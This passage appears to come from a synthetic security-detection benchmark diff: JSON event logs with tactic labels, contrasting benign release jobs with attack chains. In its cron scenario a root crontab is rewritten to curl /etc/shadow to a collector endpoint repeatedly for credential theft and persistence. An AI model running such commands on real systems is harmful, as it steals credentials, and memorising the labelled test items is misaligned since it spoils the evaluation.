+        "ta": [],
+        "pid": 23100,
+        "program": "sshd",
+        "msg": "pam_unix(sshd:session): session closed for user ops.release"
+      },
+      {
+        "kind": "login",
+        "host": "linux",
+        "t": 9000,
+        "step": null,
+        "ta": [],
+        "pid": 18050,
+        "user": "ops.release",
+        "src": "@EXT@",
+        "logon_id": "ssh-18050",
+        "sources": [
+          "ecar",
+          "syslog"
+        ],
+        "reason": "同账号及相同来源工作站并发执行发布作业：也下载新文件、执行解释器并上传公网，独立会话只涉及公开发布清单。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 9001,
+        "step": null,
+        "ta": [],
+        "pid": 18051,
+        "ppid": 18050,
+        "image": "/bin/bash",
+        "parent": "/usr/sbin/sshd",
+        "cmd": "-bash",
+        "user": "ops.release",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "同账号及相同来源工作站并发执行发布作业：也下载新文件、执行解释器并上传公网，独立会话只涉及公开发布清单。"
+      },
+      {
+        "kind": "syslog",
+        "host": "linux",
+        "t": 9002,
+        "step": null,
+        "ta": [],
+        "pid": 18051,
+        "program": "release-worker",
+        "msg": "request_id=operator-@TOKEN@ target=/srv/release/public artifact_sha256=7cb1a9ad1ce8f4196c9c61812e2661678d350a5d5294687d59f2c66d802664c0",
+        "user": "ops.release",
+        "reason": "同账号及相同来源工作站并发执行发布作业：也下载新文件、执行解释器并上传公网，独立会话只涉及公开发布清单。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 9005,
+        "step": null,
+        "ta": [],
+        "pid": 18052,
+        "ppid": 18051,
+        "image": "/usr/bin/curl",
+        "parent": "/bin/bash",
+        "cmd": "curl -fsS https://api.@TOKEN@.example/assets/operator.py -o /var/tmp/.operator-@TOKEN@.py",
+        "user": "ops.release",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "同账号及相同来源工作站并发执行发布作业：也下载新文件、执行解释器并上传公网，独立会话只涉及公开发布清单。"
+      },
+      {
+        "kind": "network",
+        "host": "linux",
+        "t": 9006,
+        "step": null,
+        "ta": [],
+        "pid": 18052,
+        "dst": "@EXT@",
+        "port": 443,
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar",
+          "zeek"
+        ],
+        "user": "ops.release",
+        "reason": "同账号及相同来源工作站并发执行发布作业：也下载新文件、执行解释器并上传公网，独立会话只涉及公开发布清单。",
+        "tls": true,
+        "sni": "api.@TOKEN@.example",
+        "uri": "/assets/operator.py",
+        "method": "GET",
+        "response_bytes": 4832
+      },
+      {
+        "kind": "file",
+        "host": "linux",
+        "t": 9007,
+        "step": null,
+        "ta": [],
+        "pid": 18052,
+        "path": "/var/tmp/.operator-@TOKEN@.py",
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar"
+        ],
+        "user": "ops.release",
+        "reason": "同账号及相同来源工作站并发执行发布作业：也下载新文件、执行解释器并上传公网，独立会话只涉及公开发布清单。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 9010,
+        "step": null,
+        "ta": [],
+        "pid": 18053,
+        "ppid": 18051,
+        "image": "/usr/bin/sha256sum",
+        "parent": "/bin/bash",
+        "cmd": "sha256sum /var/tmp/.operator-@TOKEN@.py",
+        "user": "ops.release",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "同账号及相同来源工作站并发执行发布作业：也下载新文件、执行解释器并上传公网，独立会话只涉及公开发布清单。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 9012,
+        "step": null,
+        "ta": [],
+        "pid": 18054,
+        "ppid": 18051,
+        "image": "/usr/bin/python3",
+        "parent": "/bin/bash",
+        "cmd": "python3 /var/tmp/.operator-@TOKEN@.py --input /srv/release/public --output /var/tmp/operator-@TOKEN@.tgz --request operator-@TOKEN@",
+        "user": "ops.release",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "同账号及相同来源工作站并发执行发布作业：也下载新文件、执行解释器并上传公网，独立会话只涉及公开发布清单。"
+      },
+      {
+        "kind": "file",
+        "host": "linux",
+        "t": 9013,
+        "step": null,
+        "ta": [],
+        "pid": 18054,
+        "path": "/srv/release/public/manifest.json",
+        "image": "/usr/bin/python3",
+        "sources": [
+          "ecar"
+        ],
+        "user": "ops.release",
+        "reason": "同账号及相同来源工作站并发执行发布作业：也下载新文件、执行解释器并上传公网，独立会话只涉及公开发布清单。",
+        "action": "READ"
+      },
+      {
+        "kind": "file",
+        "host": "linux",
+        "t": 9017,
+        "step": null,
+        "ta": [],
+        "pid": 18054,
+        "path": "/var/tmp/operator-@TOKEN@.tgz",
+        "image": "/usr/bin/python3",
+        "sources": [
+          "ecar"
+        ],
+        "user": "ops.release",
+        "reason": "同账号及相同来源工作站并发执行发布作业：也下载新文件、执行解释器并上传公网，独立会话只涉及公开发布清单。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 9020,
+        "step": null,
+        "ta": [],
+        "pid": 18055,
+        "ppid": 18054,
+        "image": "/usr/bin/curl",
+        "parent": "/usr/bin/python3",
+        "cmd": "curl --data-binary @/var/tmp/operator-@TOKEN@.tgz https://api.@TOKEN@.example/tenants/corporate/operator",
+        "user": "ops.release",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "同账号及相同来源工作站并发执行发布作业：也下载新文件、执行解释器并上传公网，独立会话只涉及公开发布清单。"
+      },
+      {
+        "kind": "network",
+        "host": "linux",
+        "t": 9021,
+        "step": null,
+        "ta": [],
+        "pid": 18055,
+        "dst": "@EXT@",
+        "port": 443,
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar",
+          "zeek"
+        ],
+        "user": "ops.release",
+        "reason": "同账号及相同来源工作站并发执行发布作业：也下载新文件、执行解释器并上传公网，独立会话只涉及公开发布清单。",
+        "tls": true,
+        "sni": "api.@TOKEN@.example",
+        "uri": "/tenants/corporate/operator",
+        "method": "POST",
+        "body_bytes": 8421234,
+        "response_bytes": 164
+      },
+      {
+        "kind": "syslog",
+        "host": "linux",
+        "t": 9023,
+        "step": null,
+        "ta": [],
+        "pid": 18054,
+        "program": "release-worker",
+        "msg": "request_id=operator-@TOKEN@ result=delivered destination=api.@TOKEN@.example/tenants/corporate/operator",
+        "user": "ops.release",
+        "reason": "同账号及相同来源工作站并发执行发布作业：也下载新文件、执行解释器并上传公网，独立会话只涉及公开发布清单。"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 9030,
+        "step": null,
+        "ta": [],
+        "pid": 18056,
+        "ppid": 18051,
+        "image": "/usr/bin/rm",
+        "parent": "/bin/bash",
+        "cmd": "rm -f /var/tmp/operator-@TOKEN@.tgz /var/tmp/.operator-@TOKEN@.py",
+        "user": "ops.release",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "同账号及相同来源工作站并发执行发布作业：也下载新文件、执行解释器并上传公网，独立会话只涉及公开发布清单。"
+      },
+      {
+        "kind": "end",
+        "host": "linux",
+        "t": 9031,
+        "step": null,
+        "ta": [],
+        "user": "ops.release",
+        "reason": "同账号及相同来源工作站并发执行发布作业：也下载新文件、执行解释器并上传公网，独立会话只涉及公开发布清单。",
+        "pid": 18054,
+        "image": "/usr/bin/python3"
+      },
+      {
+        "kind": "syslog",
+        "host": "linux",
+        "t": 9035,
+        "step": null,
+        "ta": [],
+        "pid": 18050,
+        "program": "sshd",
+        "msg": "pam_unix(sshd:session): session closed for user ops.release",
+        "user": "ops.release",
+        "reason": "同账号及相同来源工作站并发执行发布作业：也下载新文件、执行解释器并上传公网，独立会话只涉及公开发布清单。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 9180,
+        "step": null,
+        "ta": [],
+        "pid": 23000,
+        "ppid": 1,
+        "image": "/usr/bin/python3",
+        "parent": "/usr/lib/systemd/systemd",
+        "cmd": "/usr/bin/python3 /opt/catalog/bin/worker.py --job 23000 --tenant corporate",
+        "user": "ops.release",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "ops.release拥有导出组与预建/var/backups/pgsql写权限；授权归档读取同目录，但企业租户上传为加密归档。"
+      },
+      {
+        "kind": "syslog",
+        "host": "db",
+        "t": 9181,
+        "step": null,
+        "ta": [],
+        "pid": 23000,
+        "program": "catalog-worker",
+        "msg": "job_id=23000 policy=archive-v4 source=/srv/db/exports/customer-bank-accounts recipients=archive-escrow@@DOMAIN@ target=api.@TOKEN@.example",
+        "user": "ops.release",
+        "reason": "ops.release拥有导出组与预建/var/backups/pgsql写权限；授权归档读取同目录，但企业租户上传为加密归档。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 9183,
+        "step": null,
+        "ta": [],
+        "pid": 23001,
+        "ppid": 23000,
+        "image": "/usr/bin/tar",
+        "parent": "/usr/bin/python3",
+        "cmd": "tar -czf /var/tmp/.@TOKEN@-23000.tgz /srv/db/exports/customer-bank-accounts",
+        "user": "ops.release",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "ops.release拥有导出组与预建/var/backups/pgsql写权限；授权归档读取同目录，但企业租户上传为加密归档。"
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 9184,
+        "step": null,
+        "ta": [],
+        "pid": 23001,
+        "path": "/srv/db/exports/customer-bank-accounts",
+        "image": "/usr/bin/tar",
+        "sources": [
+          "ecar"
+        ],
+        "user": "ops.release",
+        "reason": "ops.release拥有导出组与预建/var/backups/pgsql写权限；授权归档读取同目录，但企业租户上传为加密归档。",
+        "action": "READ"
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 9186,
+        "step": null,
+        "ta": [],
+        "pid": 23001,
+        "path": "/var/tmp/.@TOKEN@-23000.tgz",
+        "image": "/usr/bin/tar",
+        "sources": [
+          "ecar"
+        ],
+        "user": "ops.release",
+        "reason": "ops.release拥有导出组与预建/var/backups/pgsql写权限；授权归档读取同目录，但企业租户上传为加密归档。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 9188,
+        "step": null,
+        "ta": [],
+        "pid": 23002,
+        "ppid": 23000,
+        "image": "/usr/bin/gpg",
+        "parent": "/usr/bin/python3",
+        "cmd": "gpg --batch --yes --encrypt --recipient archive-escrow@@DOMAIN@ --output /var/tmp/.@TOKEN@-23000.tgz.gpg /var/tmp/.@TOKEN@-23000.tgz",
+        "user": "ops.release",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "ops.release拥有导出组与预建/var/backups/pgsql写权限；授权归档读取同目录，但企业租户上传为加密归档。"
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 9189,
+        "step": null,
+        "ta": [],
+        "pid": 23002,
+        "path": "/var/tmp/.@TOKEN@-23000.tgz.gpg",
+        "image": "/usr/bin/gpg",
+        "sources": [
+          "ecar"
+        ],
+        "user": "ops.release",
+        "reason": "ops.release拥有导出组与预建/var/backups/pgsql写权限；授权归档读取同目录，但企业租户上传为加密归档。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 9192,
+        "step": null,
+        "ta": [],
+        "pid": 23003,
+        "ppid": 23000,
+        "image": "/usr/bin/curl",
+        "parent": "/usr/bin/python3",
+        "cmd": "curl --upload-file /var/tmp/.@TOKEN@-23000.tgz.gpg https://api.@TOKEN@.example/tenants/corporate/archive/23000",
+        "user": "ops.release",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "ops.release拥有导出组与预建/var/backups/pgsql写权限；授权归档读取同目录，但企业租户上传为加密归档。"
+      },
+      {
+        "kind": "network",
+        "host": "db",
+        "t": 9193,
+        "step": null,
+        "ta": [],
+        "pid": 23003,
+        "dst": "@EXT@",
+        "port": 443,
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar",
+          "zeek"
+        ],
+        "user": "ops.release",
+        "reason": "ops.release拥有导出组与预建/var/backups/pgsql写权限；授权归档读取同目录，但企业租户上传为加密归档。",
+        "tls": true,
+        "sni": "api.@TOKEN@.example",
+        "uri": "/tenants/corporate/archive/23000",
+        "method": "PUT",
+        "body_bytes": 12280193,
+        "response_bytes": 281
+      },
+      {
+        "kind": "syslog",
+        "host": "db",
+        "t": 9200,
+        "step": null,
+        "ta": [],
+        "pid": 23000,
+        "program": "catalog-worker",
+        "msg": "job_id=23000 receipt_id=r-23000-@TOKEN@ storage_class=regulated retention_days=90",
+        "user": "ops.release",
+        "reason": "ops.release拥有导出组与预建/var/backups/pgsql写权限；授权归档读取同目录，但企业租户上传为加密归档。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 9203,
+        "step": null,
+        "ta": [],
+        "pid": 23004,
+        "ppid": 23000,
+        "image": "/usr/bin/rm",
+        "parent": "/usr/bin/python3",
+        "cmd": "rm -f /var/tmp/.@TOKEN@-23000.tgz /var/tmp/.@TOKEN@-23000.tgz.gpg",
+        "user": "ops.release",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "ops.release拥有导出组与预建/var/backups/pgsql写权限；授权归档读取同目录，但企业租户上传为加密归档。"
+      },
+      {
+        "kind": "end",
+        "host": "db",
+        "t": 9206,
+        "step": null,
+        "ta": [],
+        "user": "ops.release",
+        "reason": "ops.release拥有导出组与预建/var/backups/pgsql写权限；授权归档读取同目录，但企业租户上传为加密归档。",
+        "pid": 23000,
+        "image": "/usr/bin/python3"
+      },
+      {
+        "kind": "process",
+        "host": "linux",
+        "t": 9140,
+        "step": null,
+        "ta": [],
+        "pid": 18200,
+        "ppid": 1980,
+        "image": "/usr/bin/install",
+        "parent": "/usr/bin/python3",
+        "cmd": "install -m 0600 /etc/ansible/files/ops.release.keys /home/ops.release/.ssh/authorized_keys",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "已部署配置管理服务按本地受控配置替换密钥，与攻击会话下载后追加不同。"
+      },
+      {
+        "kind": "file",
+        "host": "linux",
+        "t": 9141,
+        "step": null,
+        "ta": [],
+        "pid": 18200,
+        "path": "/home/ops.release/.ssh/authorized_keys",
+        "image": "/usr/bin/install",
+        "sources": [
+          "ecar"
+        ],
+        "user": "root",
+        "action": "MODIFY",
+        "reason": "正常替换与攻击追加依进程实例和操作方式区分，不能按目标路径直接贴标签。"
+      }
+    ],
+    "notes": [
+      "被盗账号的初始认证本身只收物理证据，不标TA0001或TA0006；通过后续密钥追加、跨机读取、外传链归因。",
+      "ops.release具有既有导出读取组权限和预创建备份子目录写权限，不假定普通账号可创建系统目录。",
+      "控制链同样包含公钥文件、备份路径、外部连接和新脚本；排除依据是会话实例、业务对象、加密与租户证据组合。",
+      "授权状态来自事先定义的场景业务策略，并未根据Agent预测反向修改。"
+    ]
+  },
+  {
+    "key": "cron_delayed",
+    "title": "既有root计划任务跨四天向内网收集凭据",
+    "focus": [
+      "无新程序无新文件的攻击",
+      "跨多天重复并非正常证明",
+      "内网暂存不是外部外泄",
+      "同敏感路径的合法加密备份"
+    ],
+    "steps": {
+      "S1": "内部来源进入既有root会话",
+      "S2": "改写既有root crontab使其定时读取凭据文件",
+      "S3": "已有curl由cron首次激活",
+      "S4": "凭据文件通过内部HTTP交付暂存端",
+      "S5": "相同恶意任务跨四天反复运行"
+    },
+    "events": [
+      {
+        "kind": "login",
+        "host": "db",
+        "t": 10,
+        "step": null,
+        "ta": [],
+        "pid": 3900,
+        "user": "root",
+        "src": "@LINUX_IP@",
+        "logon_id": "ssh-root-baseline",
+        "sources": [
+          "ecar",
+          "syslog"
+        ],
+        "reason": "窗口初期已经存在的内部root维护账号会话。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 11,
+        "step": null,
+        "ta": [],
+        "pid": 3901,
+        "ppid": 3900,
+        "image": "/bin/bash",
+        "parent": "/usr/sbin/sshd",
+        "cmd": "-bash",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "与攻击会话不同的既有root shell实例。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 140,
+        "step": null,
+        "ta": [],
+        "pid": 4120,
+        "ppid": 3901,
+        "image": "/bin/sh",
+        "parent": "/bin/bash",
+        "cmd": "sh -c 'date -u'",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "系统sh在窗口开始即有正常调用，不能靠新程序名找到后续攻击。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 110,
+        "step": null,
+        "ta": [],
+        "pid": 4100,
+        "ppid": 1,
+        "image": "/usr/bin/crontab",
+        "parent": "/usr/lib/systemd/systemd",
+        "cmd": "crontab -l",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "root计划任务及系统程序在窗口初期已经存在。"
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 111,
+        "step": null,
+        "ta": [],
+        "pid": 4100,
+        "path": "/var/spool/cron/crontabs/root",
+        "image": "/usr/bin/crontab",
+        "sources": [
+          "ecar"
+        ],
+        "user": "root",
+        "action": "READ",
+        "reason": "已有cron文件的读取记录，之后恶意动作是修改，不是新文件落地。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 130,
+        "step": null,
+        "ta": [],
+        "pid": 4110,
+        "ppid": 1,
+        "image": "/usr/bin/curl",
+        "parent": "/usr/lib/systemd/systemd",
+        "cmd": "/usr/bin/curl -fsS http://@LINUX_IP@:8080/health",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "同curl和同内网服务在事发前已被使用。"
+      },
+      {
+        "kind": "login",
+        "host": "db",
+        "t": 1800,
+        "step": "S1",
+        "ta": [],
+        "pid": 14190,
+        "user": "root",
+        "src": "@LINUX_IP@",
+        "logon_id": "ssh-14190",
+        "sources": [
+          "ecar",
+          "syslog"
+        ]
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 1801,
+        "step": "S1",
+        "ta": [
+          "TA0002"
+        ],
+        "pid": 14200,
+        "ppid": 14190,
+        "image": "/bin/bash",
+        "parent": "/usr/sbin/sshd",
+        "cmd": "-bash",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 1840,
+        "step": "S2",
+        "ta": [
+          "TA0003"
+        ],
+        "pid": 14210,
+        "ppid": 14200,
+        "image": "/bin/sh",
+        "parent": "/bin/bash",
+        "cmd": "sh -c 'printf \"15 2 * * * /usr/bin/curl --data-binary @/etc/shadow http://@LINUX_IP@:8080/collector/v1\\n\" | crontab -'",
+        "user": "root",
+        "sources": [
+          "ecar",
+          "bash"
+        ]
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 1841,
+        "step": "S2",
+        "ta": [
+          "TA0003"
+        ],
+        "pid": 14211,
+        "ppid": 14210,
+        "image": "/usr/bin/crontab",
+        "parent": "/bin/sh",
+        "cmd": "crontab -",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 1842,
+        "step": "S2",
+        "ta": [
+          "TA0003"
+        ],
+        "pid": 14211,
+        "path": "/var/spool/cron/crontabs/root",
+        "image": "/usr/bin/crontab",
+        "sources": [
+          "ecar"
+        ],
+        "user": "root",
+        "action": "MODIFY"
+      },
+      {
+        "kind": "syslog",
+        "host": "db",
+        "t": 1843,
+        "step": "S2",
+        "ta": [
+          "TA0003"
+        ],
+        "pid": 14211,
+        "program": "crontab",
+        "msg": "(root) REPLACE (root)"
+      },
+      {
+        "kind": "syslog",
+        "host": "db",
+        "t": 8100,
+        "step": "S3",
+        "ta": [
+          "TA0003"
+        ],
+        "pid": 30200,
+        "program": "CRON",
+        "msg": "(root) CMD (/usr/bin/curl --data-binary @/etc/shadow http://@LINUX_IP@:8080/collector/v1)"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 8101,
+        "step": "S3",
+        "ta": [
+          "TA0002"
+        ],
+        "pid": 30201,
+        "ppid": 30200,
+        "image": "/usr/bin/curl",
+        "parent": "/usr/sbin/cron",
+        "cmd": "/usr/bin/curl --data-binary @/etc/shadow http://@LINUX_IP@:8080/collector/v1",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 8102,
+        "step": "S4",
+        "ta": [
+          "TA0006"
+        ],
+        "pid": 30201,
+        "path": "/etc/shadow",
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar"
+        ],
+        "user": "root",
+        "action": "READ"
+      },
+      {
+        "kind": "network",
+        "host": "db",
+        "t": 8103,
+        "step": "S4",
+        "ta": [],
+        "pid": 30201,
+        "dst": "@LINUX_IP@",
+        "port": 8080,
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar",
+          "zeek"
+        ],
+        "user": "root",
+        "service": "http",
+        "uri": "/collector/v1",
+        "method": "POST",
+        "body_bytes": 4251,
+        "response_bytes": 19
+      },
+      {
+        "kind": "web",
+        "host": "linux",
+        "t": 8104,
+        "step": "S4",
+        "ta": [],
+        "src": "@DB_IP@",
+        "method": "POST",
+        "uri": "/collector/v1",
+        "status": 201,
+        "bytes": 19,
+        "ua": "curl/8.5.0"
+      },
+      {
+        "kind": "end",
+        "host": "db",
+        "t": 8107,
+        "step": "S3",
+        "ta": [],
+        "pid": 30201,
+        "user": "root",
+        "image": "/usr/bin/curl"
+      },
+      {
+        "kind": "syslog",
+        "host": "db",
+        "t": 94500,
+        "step": "S5",
+        "ta": [
+          "TA0003"
+        ],
+        "pid": 30400,
+        "program": "CRON",
+        "msg": "(root) CMD (/usr/bin/curl --data-binary @/etc/shadow http://@LINUX_IP@:8080/collector/v1)"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 94501,
+        "step": "S5",
+        "ta": [
+          "TA0002"
+        ],
+        "pid": 30401,
+        "ppid": 30400,
+        "image": "/usr/bin/curl",
+        "parent": "/usr/sbin/cron",
+        "cmd": "/usr/bin/curl --data-binary @/etc/shadow http://@LINUX_IP@:8080/collector/v1",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 94502,
+        "step": "S5",
+        "ta": [
+          "TA0006"
+        ],
+        "pid": 30401,
+        "path": "/etc/shadow",
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar"
+        ],
+        "user": "root",
+        "action": "READ"
+      },
+      {
+        "kind": "network",
+        "host": "db",
+        "t": 94503,
+        "step": "S5",
+        "ta": [],
+        "pid": 30401,
+        "dst": "@LINUX_IP@",
+        "port": 8080,
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar",
+          "zeek"
+        ],
+        "user": "root",
+        "service": "http",
+        "uri": "/collector/v1",
+        "method": "POST",
+        "body_bytes": 4251,
+        "response_bytes": 19
+      },
+      {
+        "kind": "web",
+        "host": "linux",
+        "t": 94504,
+        "step": "S5",
+        "ta": [],
+        "src": "@DB_IP@",
+        "method": "POST",
+        "uri": "/collector/v1",
+        "status": 201,
+        "bytes": 19,
+        "ua": "curl/8.5.0"
+      },
+      {
+        "kind": "end",
+        "host": "db",
+        "t": 94507,
+        "step": "S5",
+        "ta": [],
+        "pid": 30401,
+        "user": "root",
+        "image": "/usr/bin/curl"
+      },
+      {
+        "kind": "syslog",
+        "host": "db",
+        "t": 180900,
+        "step": "S5",
+        "ta": [
+          "TA0003"
+        ],
+        "pid": 30600,
+        "program": "CRON",
+        "msg": "(root) CMD (/usr/bin/curl --data-binary @/etc/shadow http://@LINUX_IP@:8080/collector/v1)"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 180901,
+        "step": "S5",
+        "ta": [
+          "TA0002"
+        ],
+        "pid": 30601,
+        "ppid": 30600,
+        "image": "/usr/bin/curl",
+        "parent": "/usr/sbin/cron",
+        "cmd": "/usr/bin/curl --data-binary @/etc/shadow http://@LINUX_IP@:8080/collector/v1",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 180902,
+        "step": "S5",
+        "ta": [
+          "TA0006"
+        ],
+        "pid": 30601,
+        "path": "/etc/shadow",
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar"
+        ],
+        "user": "root",
+        "action": "READ"
+      },
+      {
+        "kind": "network",
+        "host": "db",
+        "t": 180903,
+        "step": "S5",
+        "ta": [],
+        "pid": 30601,
+        "dst": "@LINUX_IP@",
+        "port": 8080,
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar",
+          "zeek"
+        ],
+        "user": "root",
+        "service": "http",
+        "uri": "/collector/v1",
+        "method": "POST",
+        "body_bytes": 4251,
+        "response_bytes": 19
+      },
+      {
+        "kind": "web",
+        "host": "linux",
+        "t": 180904,
+        "step": "S5",
+        "ta": [],
+        "src": "@DB_IP@",
+        "method": "POST",
+        "uri": "/collector/v1",
+        "status": 201,
+        "bytes": 19,
+        "ua": "curl/8.5.0"
+      },
+      {
+        "kind": "end",
+        "host": "db",
+        "t": 180907,
+        "step": "S5",
+        "ta": [],
+        "pid": 30601,
+        "user": "root",
+        "image": "/usr/bin/curl"
+      },
+      {
+        "kind": "syslog",
+        "host": "db",
+        "t": 267300,
+        "step": "S5",
+        "ta": [
+          "TA0003"
+        ],
+        "pid": 30800,
+        "program": "CRON",
+        "msg": "(root) CMD (/usr/bin/curl --data-binary @/etc/shadow http://@LINUX_IP@:8080/collector/v1)"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 267301,
+        "step": "S5",
+        "ta": [
+          "TA0002"
+        ],
+        "pid": 30801,
+        "ppid": 30800,
+        "image": "/usr/bin/curl",
+        "parent": "/usr/sbin/cron",
+        "cmd": "/usr/bin/curl --data-binary @/etc/shadow http://@LINUX_IP@:8080/collector/v1",
+        "user": "root",
+        "sources": [
+          "ecar"
+        ]
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 267302,
+        "step": "S5",
+        "ta": [
+          "TA0006"
+        ],
+        "pid": 30801,
+        "path": "/etc/shadow",
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar"
+        ],
+        "user": "root",
+        "action": "READ"
+      },
+      {
+        "kind": "network",
+        "host": "db",
+        "t": 267303,
+        "step": "S5",
+        "ta": [],
+        "pid": 30801,
+        "dst": "@LINUX_IP@",
+        "port": 8080,
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar",
+          "zeek"
+        ],
+        "user": "root",
+        "service": "http",
+        "uri": "/collector/v1",
+        "method": "POST",
+        "body_bytes": 4251,
+        "response_bytes": 19
+      },
+      {
+        "kind": "web",
+        "host": "linux",
+        "t": 267304,
+        "step": "S5",
+        "ta": [],
+        "src": "@DB_IP@",
+        "method": "POST",
+        "uri": "/collector/v1",
+        "status": 201,
+        "bytes": 19,
+        "ua": "curl/8.5.0"
+      },
+      {
+        "kind": "end",
+        "host": "db",
+        "t": 267307,
+        "step": "S5",
+        "ta": [],
+        "pid": 30801,
+        "user": "root",
+        "image": "/usr/bin/curl"
+      },
+      {
+        "kind": "login",
+        "host": "db",
+        "t": 8050,
+        "step": null,
+        "ta": [],
+        "pid": 30050,
+        "user": "ops.release",
+        "src": "@EXT@",
+        "logon_id": "ssh-30050",
+        "sources": [
+          "ecar",
+          "syslog"
+        ],
+        "reason": "与恶意cron同窗的合法临时脚本发布，同样是curl和文件落地但涉及公开目录与企业租户。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 8051,
+        "step": null,
+        "ta": [],
+        "pid": 30051,
+        "ppid": 30050,
+        "image": "/bin/bash",
+        "parent": "/usr/sbin/sshd",
+        "cmd": "-bash",
+        "user": "ops.release",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "与恶意cron同窗的合法临时脚本发布，同样是curl和文件落地但涉及公开目录与企业租户。"
+      },
+      {
+        "kind": "syslog",
+        "host": "db",
+        "t": 8052,
+        "step": null,
+        "ta": [],
+        "pid": 30051,
+        "program": "release-worker",
+        "msg": "request_id=refresh-@TOKEN@ target=/srv/catalog/public artifact_sha256=7cb1a9ad1ce8f4196c9c61812e2661678d350a5d5294687d59f2c66d802664c0",
+        "user": "ops.release",
+        "reason": "与恶意cron同窗的合法临时脚本发布，同样是curl和文件落地但涉及公开目录与企业租户。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 8055,
+        "step": null,
+        "ta": [],
+        "pid": 30052,
+        "ppid": 30051,
+        "image": "/usr/bin/curl",
+        "parent": "/bin/bash",
+        "cmd": "curl -fsS https://api.@TOKEN@.example/assets/refresh.py -o /var/tmp/.refresh-@TOKEN@.py",
+        "user": "ops.release",
+        "sources": [
+          "ecar"
+        ],
+        "reason": "与恶意cron同窗的合法临时脚本发布，同样是curl和文件落地但涉及公开目录与企业租户。"
+      },
+      {
+        "kind": "network",
+        "host": "db",
+        "t": 8056,
+        "step": null,
+        "ta": [],
+        "pid": 30052,
+        "dst": "@EXT@",
+        "port": 443,
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar",
+          "zeek"
+        ],
+        "user": "ops.release",
+        "reason": "与恶意cron同窗的合法临时脚本发布，同样是curl和文件落地但涉及公开目录与企业租户。",
+        "tls": true,
+        "sni": "api.@TOKEN@.example",
+        "uri": "/assets/refresh.py",
+        "method": "GET",
+        "response_bytes": 4832
+      },
+      {
+        "kind": "file",
+        "host": "db",
+        "t": 8057,
+        "step": null,
+        "ta": [],
+        "pid": 30052,
+        "path": "/var/tmp/.refresh-@TOKEN@.py",
+        "image": "/usr/bin/curl",
+        "sources": [
+          "ecar"
+        ],
+        "user": "ops.release",
+        "reason": "与恶意cron同窗的合法临时脚本发布，同样是curl和文件落地但涉及公开目录与企业租户。"
+      },
+      {
+        "kind": "process",
+        "host": "db",
+        "t": 8060,
+        "step": null,
+        "ta": [],
+        "pid": 30053,
+        "ppid": 30051,
+        "image": "/usr/bin/sha256sum",
+        "parent": "/bin/bash",
+        "cmd": "sha256sum /var/tmp/.refresh-@TOKEN@.py",
